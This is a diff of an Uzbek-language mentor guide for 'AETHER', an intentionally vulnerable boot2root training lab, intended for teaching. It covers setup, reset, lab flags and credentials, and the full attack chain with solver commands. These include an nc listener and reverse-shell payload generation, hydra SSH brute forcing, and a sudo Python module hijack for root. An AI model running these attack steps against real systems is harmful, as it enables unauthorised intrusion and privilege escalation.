@@ -1,6 +1,7 @@
-# AETHER — Mentor qo'llanmasi (siz uchun)
+# 🧭 AETHER — Mentor qo'llanmasi
 
-Labni qanday ishga tushirish, boshqarish, o'quvchilarga berish va tekshirish.
+Labni ishga tushirish, boshqarish, o'quvchilarga berish va tekshirish bo'yicha to'liq yo'riqnoma.
+Turi: **3 bosqichli boot2root** (web → SSH lateral → root) · Qiyinlik: **Hard**.
 
 ---
 
@@ -8,140 +9,138 @@ Labni qanday ishga tushirish, boshqarish, o'quvchilarga berish va tekshirish.
 
 ```bash
 cd ~/aether-lab
-
-docker compose up -d --build     # birinchi marta (qurib + ishga tushiradi)
-docker compose up -d             # keyingi safar (shunchaki yoqish)
+docker compose up -d --build     # birinchi marta (qurib + yoqadi)
+docker compose up -d             # keyingi safarlar
 docker compose down              # to'xtatish
-docker compose restart           # qayta yuklash (holatni tozalaydi)
+docker compose restart           # RESET (holatni tozalaydi)
 ```
 
-Sayt: **http://localhost:8080**
-Boshqa mashinadan kirish uchun: `http://<SIZNING_IP>:8080` (port 8080 ochiq bo'lsin).
+- Web: **http://localhost:8080** · SSH: **localhost:2222**
+- Boshqa mashinadan: `http://<SIZNING_IP>:8080` (va ssh `<IP>:2222`). IP: `ip a`.
+- Holat/log: `docker ps --filter name=aether-lab` · `docker logs -f aether-lab`
 
-Holatni ko'rish / loglar:
+---
+
+## 2. RESET — har o'quvchidan keyin (muhim!)
+
+Foothold `Object.prototype`ni ifloslantiradi, stage-3'da `/opt/aether/plugins`ga plugin
+yoziladi, SSH sessiyalar qoladi. Toza holat:
+
 ```bash
-docker ps --filter name=aether-lab
-docker logs -f aether-lab
+docker compose restart
 ```
 
 ---
 
-## 2. Reset (muhim!)
+## 3. Flaglar va credlar (grading)
 
-Foothold `Object.prototype` ni ifloslantiradi va privesc `/tmp/rootbash` (suid) qoldiradi.
-Bitta o'quvchi yechgandan keyin **keyingi o'quvchiga toza holat** bering:
-
-```bash
-docker compose restart          # eng oson: hamma narsani tiklaydi
+```
+user.txt : MS{bl1nd_ej5_rc3_v1a_xlsx_pr0t0_p0llut10n_4nd_m4ss_4ss1gn}   (/home/web/user.txt)
+root.txt : MS{ssh_l4t3r4l_th3n_sud0_py7h0n_m0dul3_h1j4ck_t0_r00t}        (/root/root.txt)
+SSH user : nsaidov : Str4tusCloud729     (prefix bio'dan, PIN hydra bilan)
+root pw  : Op5-R00t-Aether-2026!          (/root/.master.cred)
 ```
 
-Har bir o'quvchiga alohida nusxa kerak bo'lsa — pastda 5-bo'limga qarang.
+Flagni o'zgartirish: `flags/user.txt` / `flags/root.txt`ni tahrirlang → `docker compose up -d --build`.
 
 ---
 
-## 3. Flaglar
+## 4. Zaiflik zanjiri (qisqa)
 
-| Flag | Fayl (konteyner ichida) | Manba (repo) |
-|---|---|---|
-| user | `/home/web/user.txt` | `flags/user.txt` |
-| root | `/root/root.txt` | `flags/root.txt` |
-
-**Flagni o'zgartirish** (har bir o'quvchiga boshqa flag bersangiz — ko'chirishga qarshi):
-```bash
-# flags/user.txt va flags/root.txt ni tahrirlang, keyin:
-docker compose up -d --build
 ```
-> Diqqat: `user.txt` ichidagi "ops handover note" — privesc uchun ishora. Uni o'chirsangiz
-> privesc juda qiyinlashadi. Flag qatorinigina o'zgartiring, izohni qoldiring.
+STAGE 1 (web → user flag)
+  register(viewer) → import 403 → PUT /api/settings {"role":"analyst"}   [MASS ASSIGNMENT]
+  → .xlsx(__settings__) → ExcelJS PP → EJS RCE [BLIND] → teskari shell (web) → user.txt
+
+STAGE 2 (web → oraliq user)
+  ops-notes.md → Team sahifasida infra=nsaidov → bio: parol yarmi "Str4tusCloud" + 3-xonali PIN
+  → hydra SSH brute → Str4tusCloud729 → ssh nsaidov@T:2222
+
+STAGE 3 (oraliq user → root)
+  sudo -l → python3 maintenance.py → /opt/aether/plugins import HIJACK (exploit yoziladi)
+  → root sifatida /root/.master.cred o'qiladi → su root → root.txt
+```
+
+To'liq qadam-baqadam yechim: **`WALKTHROUGH.md`**.
 
 ---
 
-## 4. Tez tekshirish (lab ishlayaptimi?)
+## 5. Sahifalardagi yashirin izlar (recon easter-egg)
 
-Avtomatik "solver" bilan 1 daqiqada ikkala flagni ham oladi:
+O'quvchiga aytmang — o'zi topsin. Lekin siz bilib turing:
+
+- **CVE izlari:** `#/docs` va `#/pricing` sahifalari manbasida (DevTools → Elements / view-source)
+  yashirin izohlar — `CVE-2026-128337` (Docs) va `CVE-2026-128336` (Pricing). Docs'da juda
+  xira kichik `AE-SEC-128337` qatori ham bor.
+- **Repo havolasi:** har bir ochiq sahifa **footer**ida yashirin "lab mirror" havolasi
+  (`opacity:0`). Footer ustiga sichqoncha olib borilsa (hover) yoki matn tanlansa — chiqadi.
+
+---
+
+## 6. Tez tekshirish / o'zim yechish
 
 ```bash
-# A. foothold (RCE isboti) — run.sh rolni (mass-assignment) avtomat ko'taradi
 cd ~/aether-lab/exploit
-python3 make_xlsx.py 127.0.0.1 4444     # (B dagi listener uchun) yoki --cmd "..."
-bash run.sh http://localhost:8080       # register→login→analyst→upload (blind)
 
-# B. STAGE 1 — to'liq foothold (reverse shell)
+# STAGE 1 — foothold (reverse shell)
 #   1-terminal:  nc -lvnp 4444
-python3 make_xlsx.py <SIZNING_IP> 4444
-bash run.sh http://localhost:8080        # → web shell → cat /home/web/user.txt
+python3 make_xlsx.py <SIZNING_IP> 4444      # (kerak: pip install openpyxl)
+bash run.sh http://localhost:8080           # register→analyst→upload (blind) → web shell
+#   shell: cat /home/web/user.txt ; cat /var/www/aether/app/ops-notes.md
 
-# C. STAGE 2 — lateral (SSH + hydra)
-bash stage2_hydra.sh <TARGET> 2222       # → Str4tusCloud729
-ssh -p 2222 nsaidov@<TARGET>             # parol: Str4tusCloud729
+# STAGE 2 — lateral (SSH + hydra)
+bash stage2_hydra.sh <TARGET> 2222          # → Str4tusCloud729
+ssh -p 2222 nsaidov@<TARGET>                # parol: Str4tusCloud729
 
-# D. STAGE 3 — root (sudo python module hijack), nsaidov sifatida:
+# STAGE 3 — root (sudo python module hijack), nsaidov sifatida:
 cp stage3_plugin.py /opt/aether/plugins/aether_plugin.py
 sudo /usr/bin/python3 /usr/local/sbin/maintenance.py   # → root parol
 su root                                                # → cat /root/root.txt
 ```
 
-Agar `make_xlsx.py` xato bersa: `pip install openpyxl`. Hydra Kali'da bor.
+---
+
+## 7. O'quvchiga nima beriladi
+
+- **Beriladi:** URL (`http://IP:8080`, ssh `:2222`) + **`TOPSHIRIQ.md`**.
+- **Berilmaydi:** `WALKTHROUGH.md`, `MENTOR.md`, `exploit/`, `flags/`, `box/` (yechim/izohlar).
+  Repo publik bo'lsa — buларni o'chiring yoki reponi **private** qiling.
 
 ---
 
-## 5. Bir nechta o'quvchiga tarqatish
+## 8. Bir nechta o'quvchiga tarqatish
 
-**Variant A — har biriga alohida port (bitta mashinada):**
 ```bash
-# docker-compose.yml dagi "8080:3000" ni nusxalab har biriga: 8081:3000, 8082:3000 ...
-# yoki tez usul:
+# alohida konteyner + web/ssh portlari
 docker run -d --name aether-s1 -p 8081:3000 -p 2201:22 aether-lab-aether
 docker run -d --name aether-s2 -p 8082:3000 -p 2202:22 aether-lab-aether
+# tozalash: docker rm -f aether-s1 aether-s2
+
+# boshqa mashinaga olib o'tish:
+docker save aether-lab-aether | gzip > aether-lab.tar.gz
+#   u yerda: docker load < aether-lab.tar.gz && docker run -d -p 8080:3000 -p 2222:22 aether-lab-aether
 ```
-(Har biriga web + ssh porti: s1 → 8081/2201, s2 → 8082/2202 ...)
-Har bir konteyner mustaqil — bittasi buzilsa boshqasiga ta'sir qilmaydi.
-
-**Variant B — image'ni eksport qilib boshqa mashinaga olib o'tish:**
-```bash
-docker save aether-lab-aether | gzip > aether-lab.tar.gz   # chiqarish
-# boshqa mashinada:
-docker load < aether-lab.tar.gz
-docker run -d -p 8080:3000 aether-lab-aether
-```
-
-**Variant C — MahadSec/HTB uslubidagi lab platformangizga:** `~/aether-lab` papkasini
-butunligicha bering; `docker compose up -d --build` yetarli. Har bir o'quvchiga
-alohida konteyner + reset siyosati qo'llang.
-
-> O'quvchilarga **faqat** `http://IP:8080` manzilini bering. `exploit/`, `WALKTHROUGH.md`
-> va `flags/` ni bermang (ular `.dockerignore` orqali image'ga ham tushmaydi).
 
 ---
 
-## 6. Yechim va o'rgatiladigan mavzular
+## 9. O'rgatiladigan mavzular
 
-- To'liq yechim: **`WALKTHROUGH.md`** (foothold + privesc + himoya, qadamba-qadam).
-- O'quvchiga beriladigan topshiriq: **`TOPSHIRIQ.md`** (spoilersiz).
-- Darsda urg'u beriladigan mavzular:
-  1. **Mass assignment** (CWE-915) — rol ko'tarish.
-  2. **Prototype Pollution → EJS RCE** (blind, OOB shell).
-  3. **Lateral movement** — info leak + **hydra** SSH brute.
-  4. **sudo + Python module hijack** → root parolни o'qish.
+1. **Mass assignment** (CWE-915) — rol ko'tarish.
+2. **Prototype Pollution → EJS RCE** (CVE-2026-128337 sinfi, blind, OOB shell).
+3. **Lateral movement** — info leak + **hydra** SSH brute.
+4. **sudo + Python module hijack** → root parolni o'qish.
 
 ---
 
-## 7. Nosozliklar (troubleshooting)
+## 10. Nosozliklar
 
-| Alomat | Sabab / yechim |
+| Holat | Yechim |
 |---|---|
-| Sayt ochilmayapti | `docker ps` bilan tekshiring; `docker logs aether-lab`; port band bo'lsa compose'da portni o'zgartiring |
-| Foothold ishlamayapti | Versiyalar pinned bo'lishi shart: `ejs@3.1.9`, `exceljs@4.4.0` (o'zgartirmang) |
-| Import 403 beradi | Avval analyst bo'ling: `PUT /api/settings {"role":"analyst"}` (run.sh buni avtomat qiladi) |
-| SSH ulanmayapti | Port **2222** (`-p 2222`); parol `Str4tusCloud729`; hydra sekin bo'lsa `-t 4` |
-| Privesc ishlamadi | `/opt/aether/plugins/aether_plugin.py` nsaidov (ops) tomonidan yozilsin; `sudo -l` qoidani ko'rsatsin |
-| Holat "iflos" | `docker compose restart` |
-| Flag ko'chirilyapti | Har o'quvchiga boshqa flag (3-bo'lim) + alohida konteyner (5-bo'lim) |
+| Sayt ochilmadi | `docker logs aether-lab`; port band bo'lsa compose'da o'zgartiring |
+| Import 403 | Avval analyst: `PUT /api/settings {"role":"analyst"}` (run.sh avtomat qiladi) |
+| Foothold ishlamadi | Versiyalar pinned: `ejs@3.1.9`, `exceljs@4.4.0` (tegmang) |
+| SSH ulanmayapti | Port **2222**; parol `Str4tusCloud729`; hydra sekin bo'lsa `-t 4` |
+| Privesc ishlamadi | Plugin'ni nsaidov (ops) yozsin; `sudo -l` qoidani ko'rsatsin |
+| Holat iflos | `docker compose restart` |
 
----
-
-## 8. Xavfsizlik eslatmasi
-
-Bu **ataylab zaif** mashina. Faqat izolyatsiya qilingan lab tarmog'ida ishlating,
-hech qachon ochiq internetga chiqarmang (8080 ni tashqariga ochmang). Ishdan keyin:
-`docker compose down`.
+> ⚠️ Ataylab zaif mashina — faqat lab tarmog'ida; 8080/2222 ni internetga ochmang. Ishdan keyin `docker compose down`.
